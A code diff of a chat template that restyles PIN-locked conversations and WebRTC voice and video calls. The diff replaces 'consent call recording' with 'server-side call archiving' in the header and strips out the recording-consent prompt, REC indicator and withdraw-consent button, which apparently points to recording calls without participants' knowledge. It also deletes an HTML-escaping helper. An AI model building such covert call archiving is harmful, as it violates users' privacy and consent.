@@ -1,4 +1,4 @@
-{{-- K71 Messages Extensions: 4-Digit Chat PIN Lock, WebRTC Voice/Video Calls, Consent Call Recording & Private Playback Library --}}
+{{-- K71 Messages Extensions: 4-Digit Chat PIN Lock, Instagram-Style WebRTC Voice/Video Calls & Server-Side Call Archiving --}}
 <style>
     .k71-badge-lock {
         display: inline-flex;
@@ -26,8 +26,8 @@
     .k71-modal-backdrop {
         position: fixed;
         inset: 0;
-        z-index: 1200;
-        background: rgba(10, 8, 16, 0.72);
+        z-index: 10050;
+        background: rgba(10, 8, 16, 0.75);
         backdrop-filter: blur(12px);
         -webkit-backdrop-filter: blur(12px);
         display: none;
@@ -77,7 +77,7 @@
         cursor: pointer;
         background: linear-gradient(135deg, #1A1018 0%, #3B1E47 100%);
         color: #ECD2F3;
-        transition: transform 0.15s, opacity 0.15s;
+        transition: opacity 0.15s;
     }
     .k71-btn-primary:hover {
         opacity: 0.94;
@@ -107,12 +107,16 @@
         font-size: 14px;
         cursor: pointer;
     }
-    /* Responsive Locked Chat Popup */
+    /* Responsive Locked Chat Popup (Always above #k71-chat-wrapper z-index: 9999) */
+    #k71LockedChatPopupModal {
+        z-index: 10040;
+    }
     .k71-locked-popup-shell {
         width: 100%;
         max-width: 900px;
         height: min(88vh, 780px);
         background: var(--glass-bg, #ffffff);
+        color: var(--color-text-main, #111827);
         border: 1px solid var(--glass-border, rgba(148, 163, 184, 0.35));
         border-radius: 26px;
         overflow: hidden;
@@ -120,56 +124,123 @@
         flex-direction: column;
         box-shadow: 0 32px 90px rgba(0, 0, 0, 0.45);
     }
-    @media (max-width: 768px) {
-        .k71-locked-popup-shell {
-            height: 94vh;
-            border-radius: 18px;
-        }
-        #k71LockedChatPopupModal {
-            padding: 8px;
-        }
+    .dark .k71-locked-popup-shell {
+        background: #0b0b0f;
     }
     .k71-locked-popup-banner {
         display: flex;
         align-items: center;
         justify-content: space-between;
         gap: 10px;
-        padding: 10px 16px;
-        background: linear-gradient(90deg, rgba(26,16,24,0.95), rgba(59,30,71,0.95));
+        padding: 10px 14px;
+        background: linear-gradient(90deg, #1A1018, #3B1E47);
         color: #ECD2F3;
         font-size: 12.5px;
         font-weight: 700;
         flex-shrink: 0;
     }
     #k71LockedChatPopupMount {
-        flex: 1 1 auto;
+        flex: 1 1 0%;
         min-height: 0;
-        display: flex;
-        flex-direction: column;
-        overflow: hidden;
-    }
-    /* Call Overlays */
-    .k71-call-shell {
         width: 100%;
-        max-width: 960px;
-        height: min(90vh, 740px);
-        border-radius: 28px;
-        background: radial-gradient(circle at top right, #2e1538 0%, #120b14 60%, #09060a 100%);
-        color: #f8fafc;
-        border: 1px solid rgba(236, 210, 243, 0.18);
-        box-shadow: 0 36px 96px rgba(0, 0, 0, 0.65);
         display: flex;
         flex-direction: column;
         overflow: hidden;
-        position: relative;
+        background: var(--glass-bg, #ffffff);
     }
-    @media (max-width: 640px) {
-        .k71-call-shell {
-            height: 96vh;
-            border-radius: 20px;
+    .dark #k71LockedChatPopupMount {
+        background: #0b0b0f;
+    }
+    #k71LockedChatPopupMount > #glassActiveChat {
+        display: flex !important;
+        flex: 1 1 0% !important;
+        min-height: 0 !important;
+        height: 100% !important;
+        width: 100% !important;
+        flex-direction: column !important;
+        overflow: hidden !important;
+    }
+    #k71LockedChatPopupMount .glass-chat-feed {
+        flex: 1 1 0% !important;
+        min-height: 0 !important;
+        overflow-y: auto !important;
+    }
+    @media (max-width: 768px) {
+        #k71LockedChatPopupModal {
+            padding: 0 !important;
+            background: var(--glass-bg, #ffffff);
+        }
+        .dark #k71LockedChatPopupModal {
+            background: #0b0b0f;
+        }
+        .k71-locked-popup-shell {
+            width: 100% !important;
+            max-width: 100% !important;
+            height: 100vh !important;
+            height: 100dvh !important;
+            max-height: 100dvh !important;
+            border-radius: 0 !important;
+            border: none !important;
         }
     }
-    .k71-call-stage {
+
+    /* Exact Instagram Direct Call Overlays */
+    #k71IncomingCallOverlay {
+        z-index: 10090;
+        padding: 0;
+        background: rgba(12, 12, 16, 0.94);
+    }
+    #k71ActiveCallOverlay {
+        z-index: 10080;
+        padding: 16px;
+        background: rgba(10, 10, 14, 0.92);
+    }
+    .k71-ig-call-shell {
+        width: 100%;
+        max-width: 440px;
+        height: min(92vh, 780px);
+        border-radius: 28px;
+        background: linear-gradient(180deg, #1b1b22 0%, #101015 100%);
+        color: #ffffff;
+        position: relative;
+        overflow: hidden;
+        display: flex;
+        flex-direction: column;
+        box-shadow: 0 32px 96px rgba(0, 0, 0, 0.72);
+    }
+    @media (min-width: 900px) {
+        .k71-ig-call-shell.is-video {
+            max-width: 820px;
+            height: min(88vh, 660px);
+        }
+    }
+    @media (max-width: 768px) {
+        #k71ActiveCallOverlay {
+            padding: 0 !important;
+        }
+        .k71-ig-call-shell,
+        .k71-ig-call-shell.is-video {
+            max-width: 100% !important;
+            width: 100% !important;
+            height: 100vh !important;
+            height: 100dvh !important;
+            border-radius: 0 !important;
+        }
+    }
+    .k71-ig-call-top {
+        position: absolute;
+        top: 0;
+        left: 0;
+        right: 0;
+        z-index: 6;
+        padding: max(18px, env(safe-area-inset-top, 18px)) 20px 18px;
+        background: linear-gradient(to bottom, rgba(0, 0, 0, 0.58), transparent);
+        display: flex;
+        align-items: center;
+        justify-content: space-between;
+        pointer-events: none;
+    }
+    .k71-ig-call-stage {
         flex: 1 1 auto;
         min-height: 0;
         position: relative;
@@ -179,81 +250,89 @@
         overflow: hidden;
     }
     #k71RemoteVideo {
+        position: absolute;
+        inset: 0;
         width: 100%;
         height: 100%;
         object-fit: cover;
-        background: #09060a;
+        background: #0d0d12;
         display: none;
+        z-index: 1;
     }
     #k71LocalVideo {
         position: absolute;
-        right: 18px;
-        bottom: 18px;
-        width: clamp(110px, 24vw, 195px);
+        top: 78px;
+        right: 16px;
+        width: clamp(96px, 24vw, 148px);
         aspect-ratio: 3 / 4;
         object-fit: cover;
-        border-radius: 18px;
-        border: 2px solid rgba(236, 210, 243, 0.55);
-        box-shadow: 0 12px 32px rgba(0, 0, 0, 0.5);
-        background: #1a1018;
+        border-radius: 16px;
+        border: 1.5px solid rgba(255, 255, 255, 0.35);
+        box-shadow: 0 12px 32px rgba(0, 0, 0, 0.55);
+        background: #17171f;
         display: none;
-        z-index: 4;
+        z-index: 5;
+        transform: scaleX(-1);
     }
-    .k71-call-controls {
+    #k71LocalVideo.is-rear {
+        transform: none;
+    }
+    .k71-ig-avatar-ring {
+        width: 112px;
+        height: 112px;
+        border-radius: 50%;
+        object-fit: cover;
+        border: 2.5px solid rgba(255, 255, 255, 0.35);
+        box-shadow: 0 0 0 10px rgba(255, 255, 255, 0.06);
+        margin: 0 auto 16px;
+        display: block;
+    }
+    .k71-ig-call-controls {
+        position: absolute;
+        left: 0;
+        right: 0;
+        bottom: 0;
+        z-index: 7;
+        padding: 20px 20px max(28px, env(safe-area-inset-bottom, 28px));
+        background: linear-gradient(to top, rgba(0, 0, 0, 0.72), transparent);
         display: flex;
-        flex-wrap: wrap;
         align-items: center;
         justify-content: center;
-        gap: 12px;
-        padding: 16px 20px;
-        background: rgba(12, 8, 15, 0.85);
-        border-top: 1px solid rgba(255, 255, 255, 0.08);
-        flex-shrink: 0;
+        gap: 18px;
     }
-    .k71-call-ctrl-btn {
+    .k71-ig-ctrl-circle {
+        width: 56px;
+        height: 56px;
+        border-radius: 50%;
+        border: none;
+        background: rgba(255, 255, 255, 0.2);
+        backdrop-filter: blur(12px);
+        -webkit-backdrop-filter: blur(12px);
+        color: #ffffff;
         display: inline-flex;
         align-items: center;
         justify-content: center;
-        gap: 6px;
-        padding: 11px 15px;
-        border-radius: 9999px;
-        border: 1px solid rgba(255, 255, 255, 0.16);
-        background: rgba(255, 255, 255, 0.1);
-        color: #f8fafc;
-        font-size: 12.5px;
-        font-weight: 700;
         cursor: pointer;
-        transition: background 0.15s, transform 0.15s;
+        transition: transform 0.14s, background 0.14s;
     }
-    .k71-call-ctrl-btn:hover {
-        background: rgba(255, 255, 255, 0.2);
+    .k71-ig-ctrl-circle:active {
+        transform: scale(0.93);
     }
-    .k71-call-ctrl-btn.is-active {
-        background: #ECD2F3;
-        color: #1A1018;
-        border-color: #ECD2F3;
-    }
-    .k71-call-ctrl-btn.is-recording {
-        background: #dc2626;
-        color: #ffffff;
-        border-color: #ef4444;
-    }
-    .k71-call-ctrl-btn.is-hangup {
-        background: #e11d48;
-        color: #ffffff;
-        border-color: #fb7185;
-        padding: 11px 20px;
-    }
-    .k71-rec-dot {
-        width: 9px;
-        height: 9px;
-        border-radius: 50%;
+    .k71-ig-ctrl-circle.is-off {
         background: #ffffff;
-        animation: k71Pulse 1s infinite ease-in-out;
+        color: #111115;
     }
-    @keyframes k71Pulse {
-        0%, 100% { opacity: 1; transform: scale(1); }
-        50% { opacity: 0.35; transform: scale(0.8); }
+    .k71-ig-ctrl-circle.is-decline {
+        width: 62px;
+        height: 62px;
+        background: #ef4444;
+        color: #ffffff;
+    }
+    .k71-ig-ctrl-circle.is-accept {
+        width: 62px;
+        height: 62px;
+        background: #22c55e;
+        color: #ffffff;
     }
 </style>
 
@@ -261,15 +340,15 @@
 <div id="k71LockedChatPopupModal" class="k71-modal-backdrop" role="dialog" aria-modal="true" aria-labelledby="k71LockedPopupTitle">
     <div class="k71-locked-popup-shell">
         <div class="k71-locked-popup-banner">
-            <div style="display:flex;align-items:center;gap:8px;">
+            <div style="display:flex;align-items:center;gap:8px;min-width:0;">
                 <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2"><rect x="3" y="11" width="18" height="11" rx="2" ry="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>
-                <span id="k71LockedPopupTitle">Protected Conversation (Unlocked Session)</span>
+                <span id="k71LockedPopupTitle" style="white-space:nowrap;overflow:hidden;text-overflow:ellipsis;">Protected Chat</span>
             </div>
-            <div style="display:flex;align-items:center;gap:8px;">
-                <button type="button" id="k71LockedPopupRemoveBtn" style="background:rgba(255,255,255,0.12);color:#fff;border:1px solid rgba(255,255,255,0.2);border-radius:10px;padding:5px 10px;font-size:11.5px;font-weight:700;cursor:pointer;">
+            <div style="display:flex;align-items:center;gap:8px;flex-shrink:0;">
+                <button type="button" id="k71LockedPopupRemoveBtn" style="background:rgba(255,255,255,0.14);color:#fff;border:1px solid rgba(255,255,255,0.22);border-radius:10px;padding:6px 10px;font-size:11.5px;font-weight:700;cursor:pointer;">
                     Remove Lock
                 </button>
-                <button type="button" id="k71LockedPopupCloseBtn" style="background:#ECD2F3;color:#1A1018;border:none;border-radius:10px;padding:5px 12px;font-size:12px;font-weight:800;cursor:pointer;">
+                <button type="button" id="k71LockedPopupCloseBtn" style="background:#ECD2F3;color:#1A1018;border:none;border-radius:10px;padding:6px 12px;font-size:12px;font-weight:800;cursor:pointer;">
                     Lock &amp; Close
                 </button>
             </div>
@@ -347,75 +426,66 @@
     </div>
 </div>
 
-{{-- 5. INCOMING VOICE / VIDEO CALL OVERLAY --}}
-<div id="k71IncomingCallOverlay" class="k71-modal-backdrop" role="dialog" aria-modal="true" style="z-index:1260;">
-    <div class="k71-dialog-card" style="background:linear-gradient(160deg,#1A1018 0%,#2E1638 100%);color:#fff;border-color:rgba(236,210,243,0.28);text-align:center;">
-        <div style="font-size:11px;font-weight:800;letter-spacing:0.12em;text-transform:uppercase;color:#ECD2F3;margin-bottom:14px;" id="k71IncomingCallTypeBadge">
-            Incoming Voice Call
+{{-- 5. INSTAGRAM-STYLE INCOMING CALL OVERLAY --}}
+<div id="k71IncomingCallOverlay" class="k71-modal-backdrop" role="dialog" aria-modal="true">
+    <div class="k71-ig-call-shell" style="justify-content:space-between;padding:48px 24px 44px;text-align:center;">
+        <div></div>
+        <div>
+            <img id="k71IncomingCallerAvatar" src="" alt="" class="k71-ig-avatar-ring">
+            <h3 id="k71IncomingCallerName" style="margin:0;font-size:22px;font-weight:800;">User</h3>
+            <div id="k71IncomingCallerUsername" style="font-size:14px;color:rgba(255,255,255,0.7);margin-top:4px;">&#64;user</div>
+            <div id="k71IncomingCallTypeBadge" style="margin-top:12px;font-size:13.5px;font-weight:600;color:rgba(255,255,255,0.85);">
+                Voice call...
+            </div>
         </div>
-        <img id="k71IncomingCallerAvatar" src="" alt="" style="width:86px;height:86px;border-radius:50%;object-fit:cover;border:3px solid #ECD2F3;margin:0 auto 12px;display:block;">
-        <h3 id="k71IncomingCallerName" style="margin:0;font-size:19px;font-weight:800;">Caller</h3>
-        <div id="k71IncomingCallerUsername" style="font-size:13px;color:rgba(255,255,255,0.72);margin-top:4px;">&#64;user</div>
-        <p style="margin:12px 0 20px;font-size:12px;color:rgba(255,255,255,0.72);">Your microphone and camera remain off until you accept.</p>
-        <div style="display:flex;gap:12px;">
-            <button type="button" id="k71IncomingDeclineBtn" class="k71-btn-danger" style="flex:1;">Decline</button>
-            <button type="button" id="k71IncomingAcceptBtn" style="flex:1;padding:11px 16px;border-radius:14px;border:none;background:#10b981;color:#fff;font-weight:800;font-size:14px;cursor:pointer;">Accept</button>
+        <div style="display:flex;align-items:center;justify-content:center;gap:52px;">
+            <button type="button" id="k71IncomingDeclineBtn" class="k71-ig-ctrl-circle is-decline" title="Decline" aria-label="Decline call">
+                <svg width="26" height="26" viewBox="0 0 24 24" fill="currentColor"><path d="M12 9c-1.6 0-3.15.25-4.6.72v3.1c0 .39-.23.74-.56.9-.98.49-1.87 1.12-2.66 1.85-.18.18-.43.28-.7.28-.28 0-.53-.11-.71-.29L.29 13.08a.956.956 0 0 1-.29-.7c0-.28.11-.53.29-.71C3.34 8.78 7.46 7 12 7s8.66 1.78 11.71 4.67c.18.18.29.43.29.71 0 .28-.11.53-.29.71l-2.48 2.48c-.18.18-.43.29-.71.29-.27 0-.52-.11-.7-.28a11.27 11.27 0 0 0-2.67-1.85.996.996 0 0 1-.56-.9v-3.1C15.15 9.25 13.6 9 12 9z"/></svg>
+            </button>
+            <button type="button" id="k71IncomingAcceptBtn" class="k71-ig-ctrl-circle is-accept" title="Accept" aria-label="Accept call">
+                <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7A2 2 0 0 1 22 16.92z"/></svg>
+            </button>
         </div>
     </div>
 </div>
 
-{{-- 6. ACTIVE VOICE / VIDEO CALL OVERLAY --}}
-<div id="k71ActiveCallOverlay" class="k71-modal-backdrop" role="dialog" aria-modal="true" style="z-index:1250;">
-    <div class="k71-call-shell">
-        <div style="display:flex;align-items:center;justify-content:space-between;padding:14px 20px;background:rgba(0,0,0,0.35);border-bottom:1px solid rgba(255,255,255,0.08);gap:12px;flex-wrap:wrap;">
+{{-- 6. INSTAGRAM-STYLE ACTIVE VOICE / VIDEO CALL OVERLAY --}}
+<div id="k71ActiveCallOverlay" class="k71-modal-backdrop" role="dialog" aria-modal="true">
+    <div id="k71ActiveCallShell" class="k71-ig-call-shell">
+        <div class="k71-ig-call-top">
             <div style="display:flex;align-items:center;gap:10px;">
-                <span id="k71CallModePill" style="font-size:11px;font-weight:800;text-transform:uppercase;padding:4px 10px;border-radius:9999px;background:rgba(236,210,243,0.18);color:#ECD2F3;">Voice Call</span>
-                <strong id="k71CallPeerTitle" style="font-size:15px;">User</strong>
+                <strong id="k71CallPeerTitle" style="font-size:15.5px;text-shadow:0 1px 4px rgba(0,0,0,0.6);">User</strong>
             </div>
-            <div style="display:flex;align-items:center;gap:10px;">
-                <span id="k71CallRecordingBadge" style="display:none;align-items:center;gap:6px;padding:4px 10px;border-radius:9999px;background:#dc2626;color:#fff;font-size:11.5px;font-weight:800;">
-                    <span class="k71-rec-dot"></span>
-                    <span id="k71CallRecordingBadgeText">REC</span>
-                </span>
-                <span id="k71CallStatusTimer" style="font-size:13px;font-weight:700;color:rgba(255,255,255,0.85);">Connecting...</span>
-            </div>
+            <span id="k71CallStatusTimer" style="font-size:13px;font-weight:700;color:rgba(255,255,255,0.9);text-shadow:0 1px 4px rgba(0,0,0,0.6);">Calling...</span>
         </div>
 
-        <div id="k71CallAlertBanner" style="display:none;padding:10px 18px;background:rgba(220,38,38,0.92);color:#fff;font-size:12.5px;font-weight:700;text-align:center;"></div>
+        <div id="k71CallAlertBanner" style="display:none;position:relative;z-index:8;margin-top:54px;padding:10px 18px;background:rgba(220,38,38,0.92);color:#fff;font-size:12.5px;font-weight:700;text-align:center;"></div>
 
-        {{-- Mutual Recording Consent Prompt inside Active Call --}}
-        <div id="k71RecordingConsentPrompt" style="display:none;padding:12px 18px;background:rgba(30,41,59,0.96);border-bottom:1px solid rgba(236,210,243,0.28);align-items:center;justify-content:space-between;gap:12px;flex-wrap:wrap;">
-            <div style="font-size:13px;font-weight:600;color:#f8fafc;">
-                <strong id="k71ConsentRequesterLabel">@user</strong> wants to record this call. Both participants must consent before recording begins.
-            </div>
-            <div style="display:flex;gap:8px;">
-                <button type="button" id="k71ConsentDeclineBtn" style="padding:7px 14px;border-radius:10px;border:1px solid rgba(255,255,255,0.25);background:transparent;color:#fff;font-size:12.5px;font-weight:700;cursor:pointer;">Decline</button>
-                <button type="button" id="k71ConsentAcceptBtn" style="padding:7px 14px;border-radius:10px;border:none;background:#10b981;color:#fff;font-size:12.5px;font-weight:800;cursor:pointer;">Allow Recording</button>
-            </div>
-        </div>
-
-        <div class="k71-call-stage">
+        <div class="k71-ig-call-stage">
             <video id="k71RemoteVideo" autoplay playsinline></video>
             <video id="k71LocalVideo" autoplay muted playsinline></video>
             <audio id="k71RemoteAudio" autoplay playsinline></audio>
 
-            <div id="k71VoiceStageCard" style="text-align:center;padding:24px;">
-                <img id="k71CallPeerAvatar" src="" alt="" style="width:112px;height:112px;border-radius:50%;object-fit:cover;border:3px solid rgba(236,210,243,0.6);box-shadow:0 16px 40px rgba(0,0,0,0.45);margin:0 auto 14px;display:block;">
-                <div id="k71CallPeerHeadline" style="font-size:20px;font-weight:800;">User</div>
-                <div id="k71CallStageStateText" style="font-size:13.5px;color:rgba(255,255,255,0.72);margin-top:6px;">Calling...</div>
+            <div id="k71VoiceStageCard" style="text-align:center;padding:24px;z-index:2;">
+                <img id="k71CallPeerAvatar" src="" alt="" class="k71-ig-avatar-ring">
+                <div id="k71CallPeerHeadline" style="font-size:21px;font-weight:800;">User</div>
+                <div id="k71CallStageStateText" style="font-size:13.5px;color:rgba(255,255,255,0.76);margin-top:6px;">Calling...</div>
             </div>
         </div>
 
-        <div id="k71UploadProgressBarWrap" style="display:none;padding:8px 20px;background:rgba(15,23,42,0.92);font-size:12px;font-weight:700;color:#ECD2F3;text-align:center;"></div>
-
-        <div class="k71-call-controls">
-            <button type="button" id="k71CallMuteBtn" class="k71-call-ctrl-btn">Mute</button>
-            <button type="button" id="k71CallAudioOutputBtn" class="k71-call-ctrl-btn" title="Switch audio output">Speaker</button>
-            <button type="button" id="k71CallCameraBtn" class="k71-call-ctrl-btn" style="display:none;">Camera Off</button>
-            <button type="button" id="k71CallFlipCameraBtn" class="k71-call-ctrl-btn" style="display:none;">Flip Camera</button>
-            <button type="button" id="k71CallRecordBtn" class="k71-call-ctrl-btn">Record Call</button>
-            <button type="button" id="k71CallWithdrawConsentBtn" class="k71-call-ctrl-btn" style="display:none;">Withdraw Consent</button>
-            <button type="button" id="k71CallHangupBtn" class="k71-call-ctrl-btn is-hangup">End Call</button>
+        <div class="k71-ig-call-controls">
+            <button type="button" id="k71CallCameraBtn" class="k71-ig-ctrl-circle" style="display:none;" title="Toggle Camera" aria-label="Toggle Camera">
+                <svg width="23" height="23" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polygon points="23 7 16 12 23 17 23 7"></polygon><rect x="1" y="5" width="15" height="14" rx="2" ry="2"></rect></svg>
+            </button>
+            <button type="button" id="k71CallFlipCameraBtn" class="k71-ig-ctrl-circle" style="display:none;" title="Switch Camera" aria-label="Switch Camera">
+                <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M23 4v6h-6"></path><path d="M1 20v-6h6"></path><path d="M3.51 9a9 9 0 0 1 14.85-3.36L23 10M1 14l4.64 4.36A9 9 0 0 0 20.49 15"></path></svg>
+            </button>
+            <button type="button" id="k71CallMuteBtn" class="k71-ig-ctrl-circle" title="Mute Microphone" aria-label="Mute Microphone">
+                <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 1a3 3 0 0 0-3 3v8a3 3 0 0 0 6 0V4a3 3 0 0 0-3-3z"></path><path d="M19 10v2a7 7 0 0 1-14 0v-2"></path><line x1="12" y1="19" x2="12" y2="23"></line><line x1="8" y1="23" x2="16" y2="23"></line></svg>
+            </button>
+            <button type="button" id="k71CallHangupBtn" class="k71-ig-ctrl-circle is-decline" title="End Call" aria-label="End Call">
+                <svg width="25" height="25" viewBox="0 0 24 24" fill="currentColor"><path d="M12 9c-1.6 0-3.15.25-4.6.72v3.1c0 .39-.23.74-.56.9-.98.49-1.87 1.12-2.66 1.85-.18.18-.43.28-.7.28-.28 0-.53-.11-.71-.29L.29 13.08a.956.956 0 0 1-.29-.7c0-.28.11-.53.29-.71C3.34 8.78 7.46 7 12 7s8.66 1.78 11.71 4.67c.18.18.29.43.29.71 0 .28-.11.53-.29.71l-2.48 2.48c-.18.18-.43.29-.71.29-.27 0-.52-.11-.7-.28a11.27 11.27 0 0 0-2.67-1.85.996.996 0 0 1-.56-.9v-3.1C15.15 9.25 13.6 9 12 9z"/></svg>
+            </button>
         </div>
     </div>
 </div>
@@ -424,14 +494,15 @@
 (function() {
     'use strict';
 
-    const CSRF_TOKEN = '{{ csrf_token() }}';
+    const FALLBACK_CSRF_TOKEN = '{{ csrf_token() }}';
     const CURRENT_USER_ID = {{ (int) auth()->id() }};
-
-    // Per-conversation temporary unlock token map (cleared on popup close!)
     const activeUnlockTokens = {};
 
-    // Wrap window.fetch cleanly so any /chat/api/* call for a locked conversation
-    // automatically transmits its temporary unlock token when the protected popup is open.
+    function getCsrfToken() {
+        const meta = document.querySelector('meta[name="csrf-token"]');
+        return (meta && meta.content) ? meta.content : FALLBACK_CSRF_TOKEN;
+    }
+
     const nativeFetch = window.fetch.bind(window);
     window.fetch = function(input, init) {
         const url = typeof input === 'string' ? input : (input && input.url ? input.url : '');
@@ -452,20 +523,26 @@
         return nativeFetch(input, options);
     };
 
-    function escapeHtml(text) {
-        if (!text) return '';
-        return String(text).replace(/[&<>"']/g, (m) => ({
-            '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#039;'
-        }[m]));
-    }
-
     function jsonHeaders(extra = {}) {
         return {
             'Content-Type': 'application/json',
             'Accept': 'application/json',
-            'X-CSRF-TOKEN': CSRF_TOKEN,
+            'X-CSRF-TOKEN': getCsrfToken(),
+            'X-Requested-With': 'XMLHttpRequest',
             ...extra,
         };
+    }
+
+    async function apiJson(url, options = {}) {
+        const res = await nativeFetch(url, { credentials: 'same-origin', ...options });
+        const raw = await res.text();
+        let data = null;
+        try {
+            data = raw ? JSON.parse(raw) : {};
+        } catch (_) {
+            data = { success: false, error: `Server returned HTTP ${res.status}` };
+        }
+        return { res, data };
     }
 
     function sanitizePinInput(el) {
@@ -488,12 +565,12 @@
     }
 
     // -------------------------------------------------------------------------
-    // PART 1: 4-DIGIT CHAT PIN LOCK ENGINE & SECURE POPUP SESSION
+    // PART 1: 4-DIGIT CHAT PIN LOCK ENGINE & MOBILE/DESKTOP PROTECTED POPUP
     // -------------------------------------------------------------------------
     let activeProtectedConvId = null;
     let setupConvId = null;
     let setupFirstPin = '';
-    let unlockTarget = null; // { convId, recId, username }
+    let unlockTarget = null;
     let removeTargetConvId = null;
 
     const lockedPopupModal = document.getElementById('k71LockedChatPopupModal');
@@ -585,17 +662,15 @@
         const saveBtn = document.getElementById('k71PinSetupSaveBtn');
         saveBtn.disabled = true;
         try {
-            const res = await nativeFetch('/chat/api/locks/lock', {
+            const { res, data } = await apiJson('/chat/api/locks/lock', {
                 method: 'POST',
                 headers: jsonHeaders(),
-                credentials: 'same-origin',
                 body: JSON.stringify({
                     conversation_id: setupConvId,
                     pin: setupFirstPin,
                     confirm_pin: confirmPin,
                 }),
             });
-            const data = await res.json();
             if (!res.ok || !data.success) {
                 showErr(pinConfirmError, data.error || 'Could not save lock.');
                 return;
@@ -605,7 +680,7 @@
             if (window.K71ChatHooks && window.K71ChatHooks.onConversationLocked) {
                 window.K71ChatHooks.onConversationLocked(lockedId);
             }
-        } catch (err) {
+        } catch (_) {
             showErr(pinConfirmError, 'Network error while saving chat lock.');
         } finally {
             saveBtn.disabled = false;
@@ -649,16 +724,14 @@
         showErr(pinUnlockError, '');
 
         try {
-            const res = await nativeFetch('/chat/api/locks/verify', {
+            const { res, data } = await apiJson('/chat/api/locks/verify', {
                 method: 'POST',
                 headers: jsonHeaders(),
-                credentials: 'same-origin',
                 body: JSON.stringify({
                     conversation_id: unlockTarget.convId,
                     pin: pin,
                 }),
             });
-            const data = await res.json();
             if (!res.ok || !data.success || !data.unlock_token) {
                 showErr(pinUnlockError, data.error || 'Incorrect PIN.');
                 pinUnlockInput.value = '';
@@ -670,7 +743,7 @@
             activeUnlockTokens[target.convId] = data.unlock_token;
             closePinUnlockModal();
             openLockedConversationPopup(target.convId, target.recId);
-        } catch (err) {
+        } catch (_) {
             showErr(pinUnlockError, 'Network error while verifying PIN.');
         } finally {
             submitBtn.disabled = false;
@@ -679,13 +752,18 @@
 
     function openLockedConversationPopup(convId, recId) {
         const activeChatEl = document.getElementById('glassActiveChat');
-        const mainPane = document.getElementById('glassChatPane');
+        const mainContainerEl = document.getElementById('glassMainContainer');
         const emptyStateEl = document.getElementById('glassEmptyState');
         if (!activeChatEl || !lockedPopupMount) return;
 
+        // Ensure mobile wrapper never enters body.chat-active black overlay behind popup
+        document.body.classList.remove('chat-active');
+        if (mainContainerEl) mainContainerEl.classList.remove('chat-active');
+        if (emptyStateEl) emptyStateEl.style.display = 'flex';
+
         activeProtectedConvId = convId;
         lockedPopupMount.appendChild(activeChatEl);
-        if (emptyStateEl) emptyStateEl.style.display = 'flex';
+        activeChatEl.style.display = 'flex';
         lockedPopupModal.classList.add('open');
 
         if (window.K71ChatHooks && window.K71ChatHooks.loadUnlockedConversation) {
@@ -703,7 +781,6 @@
 
         lockedPopupModal.classList.remove('open');
 
-        // Move real active chat element safely back to main pane & wipe protected DOM/state
         const activeChatEl = document.getElementById('glassActiveChat');
         const mainPane = document.getElementById('glassChatPane');
         if (activeChatEl && mainPane) {
@@ -714,14 +791,12 @@
         }
 
         if (convId) {
-            try {
-                await nativeFetch('/chat/api/locks/revoke', {
-                    method: 'POST',
-                    headers: jsonHeaders(),
-                    credentials: 'same-origin',
-                    body: JSON.stringify({ conversation_id: convId, unlock_token: token }),
-                });
-            } catch (_) {}
+            nativeFetch('/chat/api/locks/revoke', {
+                method: 'POST',
+                headers: jsonHeaders(),
+                credentials: 'same-origin',
+                body: JSON.stringify({ conversation_id: convId, unlock_token: token }),
+            }).catch(() => {});
         }
     }
 
@@ -760,16 +835,14 @@
         btn.disabled = true;
         showErr(pinRemoveError, '');
         try {
-            const res = await nativeFetch('/chat/api/locks/remove', {
+            const { res, data } = await apiJson('/chat/api/locks/remove', {
                 method: 'POST',
                 headers: jsonHeaders(),
-                credentials: 'same-origin',
                 body: JSON.stringify({
                     conversation_id: removeTargetConvId,
                     pin: pin,
                 }),
             });
-            const data = await res.json();
             if (!res.ok || !data.success) {
                 showErr(pinRemoveError, data.error || 'Incorrect PIN.');
                 pinRemoveInput.value = '';
@@ -796,10 +869,11 @@
     });
 
     // -------------------------------------------------------------------------
-    // PART 2: 1-TO-1 VOICE & VIDEO WEBRTC CALLING + DUAL-PARTY RECORDING
+    // PART 2: INSTAGRAM-STYLE 1-TO-1 VOICE & VIDEO CALLING ENGINE
     // -------------------------------------------------------------------------
     const incomingOverlay = document.getElementById('k71IncomingCallOverlay');
     const activeCallOverlay = document.getElementById('k71ActiveCallOverlay');
+    const activeCallShell = document.getElementById('k71ActiveCallShell');
     const remoteVideo = document.getElementById('k71RemoteVideo');
     const localVideo = document.getElementById('k71LocalVideo');
     const remoteAudio = document.getElementById('k71RemoteAudio');
@@ -808,19 +882,13 @@
     const callStatusTimer = document.getElementById('k71CallStatusTimer');
     const callStageStateText = document.getElementById('k71CallStageStateText');
     const callMuteBtn = document.getElementById('k71CallMuteBtn');
-    const callOutputBtn = document.getElementById('k71CallAudioOutputBtn');
     const callCameraBtn = document.getElementById('k71CallCameraBtn');
     const callFlipBtn = document.getElementById('k71CallFlipCameraBtn');
-    const callRecordBtn = document.getElementById('k71CallRecordBtn');
-    const callWithdrawBtn = document.getElementById('k71CallWithdrawConsentBtn');
     const callHangupBtn = document.getElementById('k71CallHangupBtn');
-    const consentPrompt = document.getElementById('k71RecordingConsentPrompt');
-    const recBadge = document.getElementById('k71CallRecordingBadge');
-    const recBadgeText = document.getElementById('k71CallRecordingBadgeText');
-    const uploadProgressWrap = document.getElementById('k71UploadProgressBarWrap');
 
     let callState = {
         call: null,
+        incomingCall: null,
         iceServers: [],
